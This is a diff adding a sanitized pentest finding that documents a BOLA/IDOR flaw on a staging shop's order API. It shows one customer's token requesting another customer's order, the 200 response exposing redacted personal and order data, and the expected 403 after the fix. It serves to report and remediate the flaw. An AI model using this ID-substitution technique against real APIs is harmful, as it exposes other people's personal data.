@@ -1,0 +1,37 @@
+### F-001 - BOLA/IDOR on Order Endpoint (SANITIZED)
+### Test: authenticated Customer A requests Customer B order
+
+GET /api/orders/1041 HTTP/1.1
+Host: staging-api.shop.example
+Authorization: Bearer <REDACTED_CUSTOMER_A_JWT>
+Accept: application/json
+User-Agent: Pentest-Evidence/1.0
+
+### Response (unauthorized access confirmed)
+
+HTTP/1.1 200 OK
+Content-Type: application/json
+X-Request-Id: req-redacted-001
+
+{
+  "orderId": 1041,
+  "customerId": 2002,
+  "customerEmail": "customer.b@example.test",
+  "status": "shipped",
+  "total": 1299.00,
+  "currency": "USD",
+  "shippingAddress": {
+    "name": "Test User B",
+    "line1": "123 Redacted St",
+    "city": "Redacted City",
+    "country": "US"
+  },
+  "items": [
+    {"sku": "SKU-2044", "name": "Standing Desk", "qty": 1, "price": 1299.00}
+  ],
+  "createdAt": "2026-04-04T16:02:09Z"
+}
+
+### Expected secure response (after fix)
+# HTTP/1.1 403 Forbidden
+# {"error":"Forbidden"}
